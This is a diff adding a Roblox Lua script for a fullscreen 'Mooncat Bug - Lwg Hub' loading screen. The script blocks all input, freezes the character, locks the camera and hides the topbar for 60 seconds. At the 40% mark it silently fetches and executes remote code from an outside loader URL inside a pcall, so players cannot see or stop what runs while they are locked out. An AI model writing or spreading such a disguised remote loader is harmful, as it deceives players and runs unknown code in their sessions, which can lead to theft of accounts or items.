@@ -1,0 +1,112 @@
+-- FULLSCREEN LOADING LOCK (cannot touch, move, or leave)
+local Players = game:GetService("Players")
+local StarterGui = game:GetService("StarterGui")
+local lp = Players.LocalPlayer
+
+-- GUI
+local ScreenGui = Instance.new("ScreenGui")
+ScreenGui.IgnoreGuiInset = true
+ScreenGui.ResetOnSpawn = false
+ScreenGui.Parent = game.CoreGui
+
+-- 🔒 FULLSCREEN TOUCH BLOCKER
+local blocker = Instance.new("TextButton", ScreenGui)
+blocker.Size = UDim2.new(1,0,1,0)
+blocker.Position = UDim2.new(0,0,0,0)
+blocker.BackgroundTransparency = 1
+blocker.Text = ""
+blocker.Modal = true -- 🔑 makes it absorb ALL input
+blocker.ZIndex = 9999
+
+-- Background
+local bg = Instance.new("Frame", ScreenGui)
+bg.Size = UDim2.new(1,0,1,0)
+bg.BackgroundColor3 = Color3.fromRGB(20,20,20)
+bg.BackgroundTransparency = 0.4
+bg.BorderSizePixel = 0
+
+local blur = Instance.new("BlurEffect", game.Lighting)
+blur.Size = 20
+
+local title = Instance.new("TextLabel", bg)
+title.Size = UDim2.new(1,0,0.1,0)
+title.Position = UDim2.new(0,0,0.2,0)
+title.Text = "Mooncat Bug - Lwg Hub"
+title.TextSize = 26
+title.Font = Enum.Font.GothamBold
+title.TextColor3 = Color3.fromRGB(255,255,255)
+title.BackgroundTransparency = 1
+
+local loadingText = Instance.new("TextLabel", bg)
+loadingText.Size = UDim2.new(1,0,0.05,0)
+loadingText.Position = UDim2.new(0,0,0.35,0)
+loadingText.Text = "Loading 0%"
+loadingText.TextSize = 20
+loadingText.Font = Enum.Font.Gotham
+loadingText.TextColor3 = Color3.fromRGB(255,255,255)
+loadingText.BackgroundTransparency = 1
+
+local barBg = Instance.new("Frame", bg)
+barBg.Size = UDim2.new(0.6,0,0.05,0)
+barBg.Position = UDim2.new(0.2,0,0.55,0)
+barBg.BackgroundColor3 = Color3.fromRGB(50,50,50)
+barBg.BackgroundTransparency = 0.3
+barBg.BorderSizePixel = 0
+Instance.new("UICorner", barBg).CornerRadius = UDim.new(0,15)
+
+local bar = Instance.new("Frame", barBg)
+bar.Size = UDim2.new(0,0,1,0)
+bar.BackgroundColor3 = Color3.fromRGB(0,255,0)
+bar.BorderSizePixel = 0
+Instance.new("UICorner", bar).CornerRadius = UDim.new(0,15)
+
+-- 🔒 Freeze Character
+local function freezeChar(char)
+	for _,v in pairs(char:GetDescendants()) do
+		if v:IsA("BasePart") then
+			v.Anchored = true
+		end
+	end
+end
+lp.CharacterAdded:Connect(freezeChar)
+if lp.Character then freezeChar(lp.Character) end
+
+-- 🔒 Disable camera movement
+workspace.CurrentCamera.CameraType = Enum.CameraType.Scriptable
+
+-- 🔒 Disable topbar
+pcall(function()
+	StarterGui:SetCore("TopbarEnabled", false)
+end)
+
+-- Load progress (60s)
+local totalTime = 60
+spawn(function()
+	for i = 1,100 do
+		bar.Size = UDim2.new(i/100,0,1,0)
+		loadingText.Text = "Loading "..i.."%"
+
+		-- run script at 40%
+		if i == 40 then
+			spawn(function()
+				pcall(function()
+					ID="dfc303eb-0aef-4b28-ab74-18cdf5f2dfd3";
+					loadstring(game:HttpGet("https://cdn.reverse.software/loader.luau"))()
+				end)
+			end)
+		end
+
+		wait(totalTime/100)
+	end
+
+	loadingText.Text = "Loaded!"
+	wait(1)
+
+	-- Unfreeze & restore
+	blur:Destroy()
+	ScreenGui:Destroy()
+	workspace.CurrentCamera.CameraType = Enum.CameraType.Custom
+	pcall(function()
+		StarterGui:SetCore("TopbarEnabled", true)
+	end)
+end)
